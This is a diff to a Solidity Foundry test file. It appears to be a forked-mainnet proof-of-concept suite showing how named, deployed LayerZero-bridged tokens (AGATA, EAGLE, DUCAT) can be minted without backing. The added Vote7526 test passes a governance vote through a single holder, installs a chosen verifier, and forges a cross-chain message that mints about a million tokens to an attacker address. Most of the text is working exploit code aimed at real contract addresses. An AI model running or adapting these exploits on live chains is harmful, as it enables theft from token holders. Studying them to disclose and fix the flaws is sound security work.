@@ -41,9 +41,33 @@ abstract contract Lz is Base {
 }
 // Forked at block 26,740,000 for #7526 by skylenet:T-01a2d5ba-dc5c-7390-a76c-4dba9746ddbb: the weakest open route of two
 // minters, whose card first ran another one. The harness above is CPerezz:helper-01a2b9b9's MintersBelow25.t.sol.
-// Run: RPC=<node URL> forge test -vv --match-contract Weak7526 (via_ir = true, optimizer = true, evm_version = cancun)
+// Run: RPC=<node URL> forge test -vv -j 1 --match-contract 'Weak7526|Vote7526' (via_ir = true, optimizer = true, evm_version = cancun)
 contract Weak7526 is Lz {
     function go(address app, uint32 eid) internal { T t = T(Oa(app).token()); uint256 s = t.totalSupply(); emit log_named_uint("supply, whole tokens", s / 10 ** t.decimals()); take(app, eid, 1e6, true); uint256 g = take(app, eid, s, false); emit log_named_uint("RAW GOT", g); emit log_named_uint("supply grew, raw", t.totalSupply() - s); }
     function test_5824d908_fantom() public { go(0x5824d908411fB531FfB47E05950Eb194f41E7Da1, 30112); } // AGATA, from Fantom
     function test_474ed38c_solana() public { go(0x474eD38C256A7FA0f3B8c48496CE1102ab0eA91E, 30168); } // EAGLE, from Solana
+}
+
+struct Act { address to; uint256 value; bytes data; } struct Scp { uint32 eid; uint32 configType; bytes config; }
+interface Tv { function createProposal(bytes calldata, Act[] calldata, uint256, uint64, uint64, uint8, bool) external returns (uint256); function execute(uint256) external; function canExecute(uint256) external view returns (bool); }
+
+// DUCAT's verifiers are set by its Aragon DAO, which acts on a vote of DUCAT holders. One holder, 0x2b41a8a6, a plain
+// key, holds the voting power: it proposes a new verifier and votes yes; two days later anyone executes, and that
+// verifier alone passes a message that mints. A stranger may not propose, and before the vote the message is refused.
+contract Vote7526 is Lz {
+    address constant APP = 0x687c24313c5F7B04Fc4cca2764ac0f3E1d792e2A; address constant PLUG = 0xC53F06743Abc6ca65FE28Afdee5E604F905f0631; address constant HOLDER = 0x2b41A8a63A6c998759b460eC0DD4E60345585f6f; uint32 constant EID = 30102;
+    function test_687c2431_vote() public {
+        T t = T(APP); (address lib,) = EP2.getReceiveLibrary(APP, EID); Ul memory u = Lb(lib).getUlnConfig(APP, EID); address dvn = vm.addr(k(7526));
+        address[] memory r = new address[](1); r[0] = dvn; Scp[] memory ps = new Scp[](1); ps[0] = Scp(EID, 2, abi.encode(Ul(u.c, 1, 0, 0, r, new address[](0))));
+        Act[] memory a = new Act[](1); a[0] = Act(address(EP2), 0, abi.encodeWithSignature("setConfig(address,address,(uint32,uint32,bytes)[])", APP, lib, ps));
+        vm.prank(ME); (bool ok,) = PLUG.call(abi.encodeCall(Tv.createProposal, ("", a, 0, 0, 0, 2, false))); require(!ok, "a stranger proposed"); emit log("a stranger may not propose");
+        bytes32 peer = Oa(APP).peers(EID); uint64 n = EP2.inboundNonce(APP, EID, peer) + 1; bytes32 g = keccak256(abi.encodePacked("pq", APP, n)); bytes memory m = abi.encodePacked(bytes32(uint256(uint160(ME))), uint64(1e6 * 1e6));
+        bytes memory hd = abi.encodePacked(uint8(1), n, EID, peer, uint32(30101), bytes32(uint256(uint160(APP)))); bytes32 ph = keccak256(abi.encodePacked(g, m));
+        vm.prank(dvn); Lb(lib).verify(hd, ph, u.c); (ok,) = lib.call(abi.encodeCall(Lb.commitVerification, (hd, ph))); require(!ok, "the new verifier counted before the vote"); emit log("before the vote, the new verifier's word is refused");
+        vm.prank(HOLDER); uint256 id = Tv(PLUG).createProposal("", a, 0, 0, 0, 2, false); emit log_named_uint("proposed and voted yes by the holder, proposal", id);
+        require(!Tv(PLUG).canExecute(id), "executable at once"); emit log("not executable during the vote");
+        vm.warp(block.timestamp + 2 days + 1); vm.roll(block.number + 14400); Tv(PLUG).execute(id); emit log("two days later: executed");
+        vm.prank(dvn); Lb(lib).verify(hd, ph, u.c); Lb(lib).commitVerification(hd, ph); uint256 b = t.balanceOf(ME); vm.prank(ME); EP2.lzReceive(Or(EID, peer, n), APP, g, m, "");
+        emit log_named_uint("forger got, whole tokens", (t.balanceOf(ME) - b) / 10 ** t.decimals()); require(t.balanceOf(ME) > b, "no mint");
+    }
 }
